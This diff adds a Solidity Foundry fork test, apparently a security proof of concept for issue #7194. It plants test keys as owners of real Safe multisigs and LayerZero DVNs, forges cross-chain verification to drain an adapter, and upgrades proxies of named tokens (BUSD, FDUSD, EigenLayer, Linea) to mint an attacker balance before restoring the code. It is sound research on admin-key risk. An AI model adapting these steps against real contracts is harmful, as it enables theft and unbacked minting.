@@ -1,0 +1,77 @@
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.4;
+struct W { address addr; uint256 x; uint256 y; uint256 k; }
+interface Vm { function createSelectFork(string calldata, uint256) external returns (uint256); function envString(string calldata) external returns (string memory); function prank(address) external; function startPrank(address) external; function stopPrank() external; function deal(address, uint256) external; function warp(uint256) external; function roll(uint256) external; function store(address, bytes32, bytes32) external; function load(address, bytes32) external view returns (bytes32); function sign(uint256, bytes32) external returns (uint8, bytes32, bytes32); function createWallet(uint256) external returns (W memory); function addr(uint256) external returns (address); function mockCall(address, bytes calldata, bytes calldata) external; function clearMockedCalls() external; }
+interface T { function balanceOf(address) external view returns (uint256); function transfer(address, uint256) external returns (bool); function approve(address, uint256) external returns (bool); function totalSupply() external view returns (uint256); function decimals() external view returns (uint8); }
+abstract contract Base {
+    Vm constant vm = Vm(address(uint160(uint256(keccak256("hevm cheat code"))))); event log_named_uint(string k, uint256 v); event log_named_address(string k, address v); event log_named_bytes(string k, bytes v); event log(string s);
+    address constant ME = address(0xC0FFEE77);
+    function setUp() public virtual { vm.createSelectFork(vm.envString("RPC"), 26740000); }
+    function sg(uint256 k, bytes32 h) internal returns (bytes memory) { (uint8 v, bytes32 r, bytes32 s) = vm.sign(k, h); return abi.encodePacked(r, s, v); }
+    function es(bytes32 h) internal pure returns (bytes32) { return keccak256(abi.encodePacked("\x19Ethereum Signed Message:\n32", h)); }
+}
+
+
+struct EP { uint32 vid; address target; bytes callData; uint256 expiration; bytes signatures; } struct Ul { uint64 c; uint8 rc; uint8 oc; uint8 ot; address[] r; address[] o; } struct Or { uint32 e; bytes32 s; uint64 n; }
+interface Dv { function vid() external view returns (uint32); function quorum() external view returns (uint64); function signerSize() external view returns (uint64); function setSigner(address, bool) external; function hashCallData(uint32, address, bytes calldata, uint256) external view returns (bytes32); function quorumChangeAdmin(EP calldata) external; function execute(EP[] calldata) external; }
+interface Lb { function getUlnConfig(address, uint32) external view returns (Ul memory); function verify(bytes calldata, bytes32, uint64) external; function commitVerification(bytes calldata, bytes32) external; }
+interface En { function getReceiveLibrary(address, uint32) external view returns (address, bool); function inboundNonce(address, uint32, bytes32) external view returns (uint64); function lzReceive(Or calldata, address, bytes32, bytes calldata, bytes calldata) external payable; function delegates(address) external view returns (address); }
+interface Oa { function peers(uint32) external view returns (bytes32); function token() external view returns (address); function sharedDecimals() external view returns (uint8); }
+abstract contract Lz is Base {
+    En constant EP2 = En(0x1a44076050125825900e736c501f859c50fE728c); uint256[] ks; uint256 keys;
+    function k(uint256 i) internal pure returns (uint256) { return uint256(keccak256(abi.encode("pq dvn", i))); }
+    function sorted(uint256 n) internal { delete ks; for (uint256 i; i < n; i++) ks.push(k(i)); for (uint256 i; i < n; i++) for (uint256 j = i + 1; j < n; j++) if (vm.addr(ks[j]) < vm.addr(ks[i])) (ks[i], ks[j]) = (ks[j], ks[i]); }
+    function sgn(bytes32 h) internal returns (bytes memory r) { for (uint256 i; i < ks.length; i++) r = abi.encodePacked(r, sg(ks[i], es(h))); }
+    mapping(address => bool) set_;
+    function forgeDvn(address d, address lib, bytes memory hd, bytes32 ph) internal returns (bool) {
+        uint64 q; try Dv(d).quorum() returns (uint64 x) { q = x; } catch { emit log_named_address("  NOT a LayerZero DVN contract", d); return false; }
+        sorted(q); uint32 v = Dv(d).vid(); uint256 ex = block.timestamp + 1 days; bytes memory cd; if (!set_[d]) { set_[d] = true; cd = abi.encode(ME); bytes memory sig0 = sgn(Dv(d).hashCallData(v, d, cd, ex)); vm.prank(ME); try Dv(d).quorumChangeAdmin(EP(v, d, cd, ex, sig0)) { revert("unlisted keys took a DVN"); } catch {}
+        for (uint256 i; i < q; i++) { vm.prank(d); try Dv(d).setSigner(vm.addr(ks[i]), true) {} catch {} } keys += q; vm.prank(ME); Dv(d).quorumChangeAdmin(EP(v, d, cd, ex, sig0)); }
+        cd = abi.encodeCall(Lb.verify, (hd, ph, type(uint64).max)); EP[] memory p = new EP[](1); p[0] = EP(v, lib, cd, ex, sgn(Dv(d).hashCallData(v, lib, cd, ex))); vm.prank(ME); Dv(d).execute(p); emit log_named_address("  DVN forged", d); emit log_named_uint("    quorum", q); return true; }
+    function chosen(Ul memory u) internal pure returns (address[] memory r) { r = new address[](u.r.length + u.ot); for (uint256 i; i < u.r.length; i++) r[i] = u.r[i]; for (uint256 i; i < u.ot; i++) r[u.r.length + i] = u.o[i]; }
+    function take(address app, uint32 eid, uint256 want, bool short_) internal returns (uint256 got) {
+        T t = T(Oa(app).token()); uint256 held = t.balanceOf(app); uint256 rate = 10 ** (uint256(t.decimals()) - Oa(app).sharedDecimals()); uint256 sd = (want == 0 ? held : want) / rate; emit log_named_uint("held, whole tokens", held / 10 ** t.decimals());
+        bytes memory m = abi.encodePacked(bytes32(uint256(uint160(ME))), uint64(sd)); got = deliver(app, eid, m, short_, t); }
+    function deliver(address app, uint32 eid, bytes memory m, bool short_, T t) internal returns (uint256) {
+        bytes32 peer = Oa(app).peers(eid); require(peer != 0, "no peer"); uint64 n = EP2.inboundNonce(app, eid, peer) + 1; (address lib,) = EP2.getReceiveLibrary(app, eid); bytes32 g = keccak256(abi.encodePacked("pq", app, n)); bytes memory hd = abi.encodePacked(uint8(1), n, eid, peer, uint32(30101), bytes32(uint256(uint160(app)))); bytes32 ph = keccak256(abi.encodePacked(g, m));
+        Ul memory u = Lb(lib).getUlnConfig(app, eid); address[] memory c = chosen(u); emit log_named_uint("required", u.r.length); emit log_named_uint("optional needed", u.ot); keys = 0; bool all_ = true;
+        (bool ok,) = lib.call(abi.encodeCall(Lb.commitVerification, (hd, ph))); require(!ok, "committed with no proof"); for (uint256 i; i < c.length - (short_ ? 1 : 0); i++) if (!forgeDvn(c[i], lib, hd, ph)) { all_ = false; vm.prank(c[i]); Lb(lib).verify(hd, ph, type(uint64).max); }
+        (ok,) = lib.call(abi.encodeCall(Lb.commitVerification, (hd, ph))); if (short_) { require(!ok, "one verifier short passed"); emit log("one verifier short: refused"); return 0; } require(ok, "commit"); emit log_named_uint("signer keys forged", keys); emit log_named_uint("every verifier forged from keys", all_ ? 1 : 0);
+        uint256 b = t.balanceOf(ME); vm.prank(ME); bytes memory e; (ok, e) = address(EP2).call(abi.encodeCall(En.lzReceive, (Or(eid, peer, n), app, g, m, ""))); if (!ok) emit log_named_bytes("delivery refused", e); uint256 got = t.balanceOf(ME) - b; emit log_named_uint("forger got, whole tokens", got / 10 ** t.decimals()); return got; }
+}
+
+// Forked at block 26,740,000: five Safes that can replace a large token's code (#7194), by parithosh:01a25a43-beea
+// Run: RPC=<archive node> forge test -vv --match-contract Code
+contract Writer { function w(bytes32 s, uint256 v) external { assembly { sstore(s, v) } } }
+interface Sf { function nonce() external view returns (uint256); function getThreshold() external view returns (uint256); function getOwners() external view returns (address[] memory); function getTransactionHash(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, uint256) external view returns (bytes32); function execTransaction(address, uint256, bytes calldata, uint8, uint256, uint256, uint256, address, address, bytes calldata) external payable returns (bool); }
+contract Code is Lz {
+    address S; uint256[] own; bool placed; struct P { uint32 e; uint32 t; bytes c; }
+    function sl(address x) internal pure returns (bytes32) { return keccak256(abi.encode(x, uint256(2))); }
+    function keysOf(uint256 n) internal { for (uint256 i; i < n; i++) own.push(uint256(keccak256(abi.encode("pq owner", i)))); for (uint256 i; i < n; i++) for (uint256 j = i + 1; j < n; j++) if (vm.addr(own[j]) < vm.addr(own[i])) (own[i], own[j]) = (own[j], own[i]); }
+    function place() internal { address p = address(1); for (uint256 i; i < own.length; i++) { address x = vm.addr(own[i]); vm.store(S, sl(p), bytes32(uint256(uint160(x)))); p = x; } vm.store(S, sl(p), bytes32(uint256(1))); vm.store(S, bytes32(uint256(3)), bytes32(own.length)); placed = true; }
+    function sig(bytes32 h, uint256 n) internal returns (bytes memory r) { for (uint256 i; i < n; i++) r = abi.encodePacked(r, sg(own[i], h)); }
+    // one order of a Safe on test keys in its owners' places; refused with the real owners, with a key fewer, and from a stranger
+    function act(address to, bytes memory d) internal { uint256 t = Sf(S).getThreshold(); bytes32 h = Sf(S).getTransactionHash(to, 0, d, 0, 0, 0, 0, address(0), address(0), Sf(S).nonce());
+        if (!placed) { emit log_named_uint("owners", Sf(S).getOwners().length); emit log_named_uint("keys needed", t); keysOf(t); (bool r,) = S.call(abi.encodeCall(Sf.execTransaction, (to, 0, d, 0, 0, 0, 0, address(0), address(0), sig(h, t)))); require(!r, "real owners"); place(); (r,) = S.call(abi.encodeCall(Sf.execTransaction, (to, 0, d, 0, 0, 0, 0, address(0), address(0), sig(h, t - 1)))); require(!r, "one short"); (r,) = to.call(d); require(!r, "stranger"); emit log("the real owners' Safe, one key fewer and a stranger are refused"); }
+        require(Sf(S).execTransaction(to, 0, d, 0, 0, 0, 0, address(0), address(0), sig(h, t)), "exec"); }
+    function grew(address t, uint256 s) internal { uint256 d = 10 ** T(t).decimals(); emit log_named_uint("all of it before, whole tokens", s / d); emit log_named_uint("made-up tokens the attacker holds", T(t).balanceOf(ME) / d); require(T(t).totalSupply() > s && T(t).balanceOf(ME) > 0, "nothing minted"); }
+    address constant HB = 0x04A1936791d1e1F1ec9D6Fd466dF4506D7740FA4; address constant HF = 0x690C3Eebf6ee237f00fc96f9766282F096C191cC; address constant HE = 0x507d4933EC93ABceb274C47B548512255c1C29e3; address constant HL = 0x52B335fD4d229C4B4FFa6190526e4b5Fb8e3Fb09; address constant HG = 0x307Ec7CBF01d59B5216065E6605BEe34598062dA;
+    bytes32 constant IMPL = bytes32(uint256(keccak256("eip1967.proxy.implementation")) - 1);
+    function slotOf(address t, address h) internal view returns (bytes32) { uint256 b = T(t).balanceOf(h); require(b != 0, "no balance"); bytes32 n = keccak256(abi.encode(h, bytes32(0x52c63247e1f47db19d5ce0460030c497f067ca4cebf71ba98eeadabe20bace00))); if (uint256(vm.load(t, n)) == b) return keccak256(abi.encode(ME, bytes32(0x52c63247e1f47db19d5ce0460030c497f067ca4cebf71ba98eeadabe20bace00)));
+        for (uint256 i; i < 400; i++) if (uint256(vm.load(t, keccak256(abi.encode(h, i)))) == b) return keccak256(abi.encode(ME, i)); revert("slot"); }
+    // new code writes the attacker's balance, then the real code goes back
+    function orders(address t, address adm, address h, bool five) internal returns (bytes memory a, bytes memory b) { address real = address(uint160(uint256(vm.load(t, IMPL)))); emit log_named_address("the token's code", real); address w = address(new Writer()); uint256 v = 1e10 * 10 ** T(t).decimals();
+        a = abi.encodeWithSignature("upgradeAndCall(address,address,bytes)", t, w, abi.encodeCall(Writer.w, (slotOf(t, h), v))); b = five ? abi.encodeWithSignature("upgradeAndCall(address,address,bytes)", t, real, "") : abi.encodeWithSignature("upgrade(address,address)", t, real); adm; }
+    function done(address t, uint256 s, bytes32 c) internal { uint256 d = 10 ** T(t).decimals(); require(vm.load(t, IMPL) == c, "code not back"); emit log_named_uint("all of it before, whole tokens", s / d); uint256 g = T(t).balanceOf(ME); emit log_named_uint("made-up tokens the attacker holds", g / d); vm.prank(ME); require(T(t).transfer(address(0xBEEF77), g), "transfer"); require(T(t).balanceOf(address(0xBEEF77)) == g, "not sent"); emit log("with the real code back, he sends all of it on"); }
+    function one(address s_, address t, address adm, address h, bool five) internal { S = s_; uint256 s = T(t).totalSupply(); bytes32 c = vm.load(t, IMPL); (bytes memory a, bytes memory b) = orders(t, adm, h, five); act(adm, a); act(adm, b); done(t, s, c); }
+    function test_busd0() public { address t = 0x35D8949372D46B7a3D5A56006AE77B215fc69bC0; one(0xaaDa24358620d4638a2eE8788244c6F4b197Ca16, t, 0x65A7042460932A8E7B6aA9C765c2BAE5F4535C22, HB, true); }
+    function test_fdusd() public { one(0xfa771871d3d5c85e156D3d379E2FF7699C4d6a66, 0xc5f0f7b66764F6ec8C8Dff7BA683102295E16409, 0xbB812B978E41929E86Ad9eA8C1025710FeE85957, HF, false); }
+    function test_earneth() public { one(0x81698f87C6482bF1ce9bFcfC0F103C4A0Adf0Af0, 0xBBFC8683C8fE8cF73777feDE7ab9574935fea0A4, 0xfCFBFa1911Ef1Cd79BB1CE9E8a3823a16676E907, HE, true); }
+    function test_linea() public { one(0x892bb7EeD71efB060ab90140e7825d8127991DD3, 0x1789e0043623282D5DCc7F213d703C6D8BAfBB04, 0x0CcbF317edf1f960fe49B659b6d17cBC596DFAdA, HL, true); }
+    address constant EX = 0x369e6F597e22EaB55fFb173C6d9cD234BD699111; address constant EG = 0xec53bF9167f50cDEB3Ae105f56099aaaB9061F83; address constant EA = 0x8b9566AdA63B64d1E1dcF1418b43fd1433b72444;
+    function asOwner(address o, bytes memory d) internal pure returns (bytes memory) { return abi.encodeCall(Sf.execTransaction, (EA, 0, d, 0, 0, 0, 0, address(0), address(0), abi.encodePacked(bytes32(uint256(uint160(o))), bytes32(0), uint8(1)))); }
+    function test_eigen_nine() public { S = 0xFEA47018D632A77bA579846c840d5706705Dc598; uint256 s = T(EG).totalSupply(); bytes32 c = vm.load(EG, IMPL); (bytes memory a, bytes memory b) = orders(EG, EA, HG, false); act(EX, asOwner(S, a)); act(EX, asOwner(S, b)); done(EG, s, c); }
+    function test_eigen_three() public { S = 0x461854d84Ee845F905e0eCf6C288DDEEb4A9533F; address tl = 0xC06Fd4F821eaC1fF1ae8067b36342899b57BAa2d; uint256 s = T(EG).totalSupply(); bytes32 c = vm.load(EG, IMPL); (bytes memory a, bytes memory b) = orders(EG, EA, HG, false); (, bytes memory r) = tl.call(abi.encodeWithSignature("getMinDelay()")); uint256 w = abi.decode(r, (uint256)); emit log_named_uint("the timelock waits, seconds", w);
+        bytes memory x = abi.encodeWithSignature("schedule(address,uint256,bytes,bytes32,bytes32,uint256)", EX, 0, asOwner(tl, a), bytes32(0), bytes32(0), w); bytes memory y = abi.encodeWithSignature("schedule(address,uint256,bytes,bytes32,bytes32,uint256)", EX, 0, asOwner(tl, b), bytes32(0), bytes32(0), w); act(tl, x); act(tl, y); x = abi.encodeWithSignature("execute(address,uint256,bytes,bytes32,bytes32)", EX, 0, asOwner(tl, a), bytes32(0), bytes32(0)); y = abi.encodeWithSignature("execute(address,uint256,bytes,bytes32,bytes32)", EX, 0, asOwner(tl, b), bytes32(0), bytes32(0));
+        vm.warp(block.timestamp + w - 1); vm.prank(S); (bool ok,) = tl.call(x); require(!ok, "ran early"); emit log("one second before the wait ends the order is refused"); vm.warp(block.timestamp + 1); act(tl, x); act(tl, y); done(EG, s, c); }
+}
